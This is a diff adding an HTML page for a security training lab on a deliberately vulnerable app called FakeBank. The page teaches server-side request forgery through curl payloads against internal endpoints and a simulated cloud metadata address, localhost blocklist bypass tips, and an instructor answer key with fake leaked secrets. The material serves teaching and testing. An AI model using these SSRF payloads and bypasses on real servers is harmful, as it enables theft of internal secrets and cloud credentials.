@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Lab 5 · SSRF · Level 6 · FakeBank</title>
+  <link rel="stylesheet" href="/lab6.css">
+</head>
+<body>
+  <header><nav class="navbar"><div class="container">
+    <div class="logo"><h1>🏦 FakeBank · Level 6</h1></div>
+    <ul class="nav-links">
+      <li><a href="/lab6">All L6 Labs</a></li>
+      <li><a href="/lab">Recon Lab</a></li>
+      <li><button class="toggle-btn" id="mode">👁 Student</button></li>
+    </ul>
+  </div></nav></header>
+
+  <section class="lab-head tt-ssrf">
+    <div class="container">
+      <a class="backlink" href="/lab6">← All Level 6 labs</a>
+      <h1>🌐 Lab 5 — SSRF (Server-Side Request Forgery)</h1>
+      <p class="lead">Trick the <b>server</b> into making requests to internal places you can't reach directly.
+      <i>Like sweet-talking the mailroom clerk — who has back-room access — into fetching a confidential file and
+      handing it to you. The "confused deputy."</i></p>
+      <div class="tags"><span class="owasp-tag">OWASP A10:2021</span><span class="pill">Tools: curl · Burp</span><span class="pill">~35 min</span><span class="pill">3 tasks</span></div>
+    </div>
+  </section>
+
+  <main><div class="container">
+
+    <div class="legalbox">FakeBank's cloud-metadata endpoint is <b>simulated locally</b> for safety. On a real cloud host, never point SSRF probes at the live <code>169.254.169.254</code> metadata address of a system you don't own.</div>
+
+    <div class="task-card accent-ssrf">
+      <div class="task-head"><span class="task-num">LAB 5.1</span><span class="difficulty diff-beginner">Beginner</span><h4>Make the server fetch its own internal API</h4></div>
+      <div class="code-block">curl -s -X POST -H 'Content-Type: application/json' \
+  -d '{"url":"http://localhost:3000/api/internal/admin"}' \
+  http://localhost:3000/api/v1/fetch-url</div>
+      <div class="deliver"><span class="lbl">Deliverable</span>The internal secret the server hands back.</div>
+      <details class="ins"><summary>Instructor — verified</summary>Returns <code>admin_key: ssrf-admin-key-12345</code> (<code>server.js:769</code>). You never reached <code>/api/internal/admin</code> yourself — the server did it for you.</details>
+    </div>
+
+    <div class="task-card accent-ssrf">
+      <div class="task-head"><span class="task-num">LAB 5.2</span><span class="difficulty diff-intermediate">Intermediate</span><h4>Pivot to other internal services</h4></div>
+      <div class="code-block">for u in http://127.0.0.1:3000/api/v1/debug http://localhost:3000/api/internal/backup; do
+  curl -s -X POST -H 'Content-Type: application/json' -d "{\"url\":\"$u\"}" http://localhost:3000/api/v1/fetch-url; echo; done</div>
+      <div class="deliver"><span class="lbl">Deliverable</span>Which internal secrets you pulled (name at least two).</div>
+      <details class="ins"><summary>Instructor — verified</summary>debug → <code>jwt_secret: super-secret-jwt-key-12345</code>, <code>db_password: SecurePass123</code>; backup → <code>ftp_creds: backup_user:Backup2024!</code>. Chains with Access Control: the leaked jwt_secret now lets you sign valid tokens.</details>
+    </div>
+
+    <div class="task-card accent-ssrf">
+      <div class="task-head"><span class="task-num">LAB 5.3</span><span class="difficulty diff-advanced">Advanced</span><h4>SSRF → cloud metadata → credentials</h4></div>
+      <div class="code-block">curl -s -X POST -H 'Content-Type: application/json' \
+  -d '{"url":"http://169.254.169.254/latest/meta-data"}' \
+  http://localhost:3000/api/v1/fetch-url</div>
+      <div class="deliver"><span class="lbl">Deliverable</span>The cloud AccessKeyId leaked, and why this is catastrophic in real cloud.</div>
+      <details class="ins"><summary>Instructor — verified</summary>Returns simulated EC2 metadata incl. <code>AccessKeyId: AKIAIOSFODNN7EXAMPLE</code>. CWE-918 — <code>AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N</code> = <span class="score">8.6 High</span>. This is the 2019 Capital One breach: SSRF → IMDS → IAM creds → the account. Fix: allowlist hosts, block link-local/private ranges, require IMDSv2.</details>
+    </div>
+
+    <div class="lesson"><b>Watch for:</b> FakeBank uses a <i>blocklist</i> (localhost/127.0.0.1) — blocklists are always incomplete (try <code>0.0.0.0</code>, <code>[::1]</code>, decimal IPs). Blind SSRF returns nothing visible — use a callback listener.</div>
+
+    <div class="pager"><a href="/lab6/dast">← DAST</a><a href="/lab6/fuzzing">Next: Fuzzing →</a></div>
+  </div></main>
+
+  <footer><div class="container">
+    <p>&copy; 2026 FakeBank — Level 6. Educational use on your own local copy only.</p>
+    <p class="disclaimer">⚠️ Answer keys are hidden in Student view. Never test systems you don't own.</p>
+  </div></footer>
+  <script src="/lab6.js"></script>
+</body>
+</html>
